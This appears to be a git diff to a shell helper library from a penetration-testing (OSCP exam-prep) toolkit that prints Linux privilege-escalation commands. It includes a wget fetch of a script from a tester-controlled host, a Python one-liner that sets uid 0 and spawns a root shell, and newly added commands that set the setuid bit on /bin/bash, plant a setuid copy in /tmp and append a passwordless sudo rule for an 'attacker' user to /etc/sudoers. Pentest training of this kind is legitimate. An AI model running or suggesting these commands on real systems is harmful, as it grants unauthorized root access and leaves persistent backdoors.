@@ -8,6 +8,8 @@ source $SCRIPTDIR/linux_cve.sh
 source $SCRIPTDIR/supply_chain.sh
 # shellcheck source=~/oscp/scripts/common/linux_build_tools.sh
 source $SCRIPTDIR/linux_build_tools.sh
+# shellcheck source=~/oscp/scripts/common/docker.sh
+source $SCRIPTDIR/docker.sh
 linux_esclation_strategy() {
     echo 'Linux Manual Enumeration'
     echo "wget http://$http_ip:$http_port/linux_auto.sh"
@@ -277,4 +279,15 @@ get_python_euid0_to_root() {
         cmd="/bin/bash"
     fi
     echo "python$python_version -c \"import os; import pty; os.initgroups(\\\"root\\\", 0); os.setregid(0, 0); os.setreuid(0, 0); pty.spawn(\\\"$cmd\\\")\""
+}
+
+get_common_sudo_root_methods() {
+    echo "Common root methods if able to run sudo"
+    echo "chmod +s /bin/bash"
+	echo "cp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash"
+    if [[ -z $target_username ]]; then
+        target_username="attacker"
+    fi
+	echo "echo '$target_username ALL=(ALL) NOPASSWD: ALL' >> /etc/sudoers"
+
 }
